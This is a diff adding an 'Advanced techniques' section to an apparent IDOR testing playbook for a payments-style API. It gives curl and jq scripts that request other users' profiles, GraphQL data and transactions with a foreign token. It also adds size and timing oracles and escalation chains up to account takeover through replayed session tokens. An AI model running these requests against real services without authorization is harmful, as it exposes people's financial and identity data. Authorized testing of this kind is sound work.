@@ -89,6 +89,85 @@ Token B + B's ID → 200: {"esewa_id":"9845234567","name":"User B",...}
 Verdict: [IDOR/NO IDOR/PARTIAL] — [explanation]
 ```
 
+## Advanced techniques
+
+### Automated jq-based response diff
+
+```bash
+# Capture both baselines and cross-access in one pass
+A_OWN=$(curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer TOKEN_A" "https://TARGET/api/users/USER_A_ID/profile")
+B_OWN=$(curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer TOKEN_B" "https://TARGET/api/users/USER_B_ID/profile")
+A_CROSS=$(curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -H "Authorization: Bearer TOKEN_A" "https://TARGET/api/users/USER_B_ID/profile")
+
+# Deep structural diff — extract all leaf keys and compare
+echo "$B_OWN" | jq -S '[paths(scalars) as $p | {key: ($p | join(".")), val: getpath($p)}]' > /tmp/b_own.json
+echo "$A_CROSS" | jq -S '[paths(scalars) as $p | {key: ($p | join(".")), val: getpath($p)}]' > /tmp/a_cross.json
+diff <(jq -r '.[] | "\(.key)=\(.val)"' /tmp/b_own.json) \
+     <(jq -r '.[] | "\(.key)=\(.val)"' /tmp/a_cross.json)
+# Identical output = CONFIRMED IDOR (A got B's exact data)
+```
+
+### GraphQL-specific cross-user diff
+
+```bash
+# Many apps use GraphQL where user scoping bugs hide in nested resolvers
+curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -X POST "https://TARGET/graphql" \
+  -H "Authorization: Bearer TOKEN_A" \
+  -H "Content-Type: application/json" \
+  -d '{"query":"{ user(id:\"USER_B_ID\") { email phone balance kycStatus transactions { amount } } }"}'
+```
+
+### Response size oracle (blind IDOR detection)
+
+When response bodies are encrypted or opaque, compare `Content-Length` or `SIZE`:
+```bash
+# Same endpoint, different user IDs — if sizes match another user's baseline, likely IDOR
+for ID in USER_A_ID USER_B_ID USER_C_ID NONEXIST_ID; do
+  SIZE=$(curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "%{size_download}" \
+    -H "Authorization: Bearer TOKEN_A" "https://TARGET/api/users/$ID/profile")
+  echo "$ID → $SIZE bytes"
+done
+# Pattern: own ID and cross ID return same large size; nonexistent returns small → IDOR
+```
+
+### Timing-based cross-user detection
+
+```bash
+# Measure response time — a cache hit for user A's own data vs fresh DB query for B's data
+# can confirm the server is actually fetching B's record
+for i in $(seq 1 5); do
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "own: %{time_total}s\n" \
+    -H "Authorization: Bearer TOKEN_A" "https://TARGET/api/users/USER_A_ID/profile"
+  curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -o /dev/null -w "cross: %{time_total}s\n" \
+    -H "Authorization: Bearer TOKEN_A" "https://TARGET/api/users/USER_B_ID/profile"
+done
+```
+
+### Diff patterns for common data leakage
+
+| Diff result | Interpretation | Severity |
+|---|---|---|
+| Cross-access returns B's exact JSON | Full IDOR — no access control on this endpoint | Critical (financial) / High (PII) |
+| Cross-access returns B's data minus sensitive fields | Partial IDOR — filtering applied but incomplete | Medium–High |
+| Cross-access returns A's own data despite B's ID | Server ignores ID param, uses token — secure | Not a finding |
+| Cross-access returns 403/404 | Proper authorization enforcement | Not a finding |
+| Cross-access returns different error for valid vs invalid ID | User enumeration oracle | Low |
+| Response sizes differ between valid cross-user and invalid ID | Blind IDOR indicator — investigate further | Medium (needs confirmation) |
+
+### Escalation chains from confirmed diff
+
+- **Read IDOR → Write IDOR**: If GET leaks data, test PUT/PATCH/DELETE on the same resource with cross-user token
+- **Profile IDOR → KYC document IDOR**: User ID from profile leak → try `/users/{id}/kyc-documents`
+- **Balance IDOR → Transaction IDOR**: Confirmed balance leak → try `/users/{id}/transactions` for full history
+- **Metadata IDOR → Account takeover**: Internal fields (cas_id, session tokens in response) → replay for ATO
+
 ## What to report
 
 - **Critical**: Full financial data (balance, transactions) accessible cross-user.
